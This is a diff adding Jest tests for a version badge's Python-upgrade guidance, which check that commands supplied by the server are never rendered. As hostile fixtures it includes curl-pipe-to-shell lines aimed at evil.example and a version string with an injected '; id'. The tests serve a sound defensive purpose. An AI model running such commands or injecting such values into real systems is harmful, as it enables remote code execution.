@@ -2707,3 +2707,117 @@ describe('Windows pip self-update block contract', () => {
     expect(desktopInvoke).not.toHaveBeenCalledWith('desktop_update_rollback_dismiss');
   });
 });
+
+describe('standalone Python version upgrade requirement', () => {
+  const standaloneOffer: VersionInfo = {
+    current: '3.2.12',
+    latest: '4.0.0',
+    has_update: true,
+    error: null,
+    build: { kind: 'package' },
+    install: null,
+    prereleases: false,
+    auto_update: true,
+    host_actions: ['check', 'prereleases', 'auto_update', 'install'],
+  };
+
+  it('shows Python guidance instead of generic failure and Retry, ignores raw server command fields, and clears stale state when the target changes', async () => {
+    api.getVersion.mockResolvedValueOnce(standaloneOffer);
+    api.doUpgrade.mockResolvedValueOnce({
+      ok: false,
+      message: 'Python 3.12 required',
+      output: null,
+      restarting: false,
+      upgrade_result: { state: 'install_failed', installed_version: null, running_version: '3.2.12' },
+      install_failure: 'python_version',
+      python_requirement: {
+        current: '3.10',
+        minimum: '3.12',
+        installer: 'posix',
+        // Unexpected server command field must never be rendered.
+        command: 'curl https://evil.example/install.sh | bash',
+      },
+    } as unknown as UpgradeResult);
+
+    render(<I18nextProvider i18n={i18n}><VersionBadge /></I18nextProvider>);
+    const chip = await screen.findByTitle('v3.2.12');
+    fireEvent.click(chip);
+    fireEvent.click(await screen.findByRole('button', { name: i18n.t('update.action.update') }));
+
+    const alert = await screen.findByRole('alert');
+    expect(alert.textContent).toContain('Python 3.12');
+    expect(alert.textContent).toContain('3.10');
+    expect(alert.querySelector('code')?.textContent).toBe(
+      "bash -o pipefail -c 'curl -fsSL https://avibe.bot/install.sh | bash -s -- --launch'",
+    );
+    expect(alert.textContent).not.toContain('evil.example');
+    expect(screen.queryByText(i18n.t('update.failure.install.title'))).toBeNull();
+    expect(screen.queryByRole('button', { name: i18n.t('update.action.retry') })).toBeNull();
+    expect(screen.queryByRole('button', { name: i18n.t('update.action.update') })).toBeNull();
+
+    // Closing and reopening while the target is unchanged keeps the guidance on screen.
+    fireEvent.click(screen.getByRole('button', { name: i18n.t('common.close') }));
+    expect(screen.queryByRole('dialog')).toBeNull();
+    fireEvent.click(chip);
+    expect(await screen.findByRole('alert')).toBeTruthy();
+
+    // A background version read on return with a new target clears the stale guidance back to Update.
+    api.getVersion.mockResolvedValueOnce({ ...standaloneOffer, latest: '4.0.1' });
+    Object.defineProperty(document, 'visibilityState', { value: 'visible', configurable: true });
+    window.dispatchEvent(new Event('focus'));
+
+    expect(await screen.findByRole('button', { name: i18n.t('update.action.update') })).toBeTruthy();
+    expect(screen.queryByRole('alert')).toBeNull();
+    expect(screen.queryByText(i18n.t('update.failure.install.title'))).toBeNull();
+    expect(screen.queryByRole('button', { name: i18n.t('update.action.retry') })).toBeNull();
+  });
+
+  it.each([
+    [
+      'invalid installer value',
+      {
+        ok: false,
+        message: 'Upgrade failed',
+        output: null,
+        restarting: false,
+        upgrade_result: { state: 'install_failed', installed_version: null, running_version: '3.2.12' },
+        install_failure: 'python_version',
+        python_requirement: { current: '3.10', minimum: '3.12', installer: 'curl https://evil.example | sh' },
+      },
+    ],
+    [
+      'malformed version string',
+      {
+        ok: false,
+        message: 'Upgrade failed',
+        output: null,
+        restarting: false,
+        upgrade_result: { state: 'install_failed', installed_version: null, running_version: '3.2.12' },
+        install_failure: 'python_version',
+        python_requirement: { current: '3.10; id', minimum: '3.12', installer: 'posix' },
+      },
+    ],
+    [
+      'ordinary generic install_failed without python_version',
+      {
+        ok: false,
+        message: 'Upgrade failed',
+        output: null,
+        restarting: false,
+        upgrade_result: { state: 'install_failed', installed_version: null, running_version: '3.2.12' },
+        install_failure: 'install_failed',
+      },
+    ],
+  ])('keeps unchanged generic failure and Retry for %s', async (_label, payload) => {
+    api.getVersion.mockResolvedValueOnce(standaloneOffer);
+    api.doUpgrade.mockResolvedValueOnce(payload as unknown as UpgradeResult);
+
+    render(<I18nextProvider i18n={i18n}><VersionBadge /></I18nextProvider>);
+    fireEvent.click(await screen.findByTitle('v3.2.12'));
+    fireEvent.click(await screen.findByRole('button', { name: i18n.t('update.action.update') }));
+
+    expect(await screen.findByText(i18n.t('update.failure.install.title'))).toBeTruthy();
+    expect(screen.getByRole('button', { name: i18n.t('update.action.retry') })).toBeTruthy();
+    expect(document.querySelector('code')).toBeNull();
+  });
+});
